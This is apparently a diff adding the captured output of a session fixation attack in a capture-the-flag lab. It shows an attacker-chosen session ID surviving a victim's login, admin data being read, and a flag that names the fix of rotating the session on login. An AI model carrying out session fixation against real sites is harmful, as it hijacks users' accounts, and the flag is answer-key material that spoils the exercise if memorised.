@@ -1,0 +1,6 @@
+Set-Cookie: SID=attacker-chosen-123; Path=/
+{"ok":true}
+[*] victim's SID after login: attacker-chosen-123
+{"secret":"FLAG{rotate_session_on_login}","user":"admin"}
+
+[+] FLAG: FLAG{rotate_session_on_login}
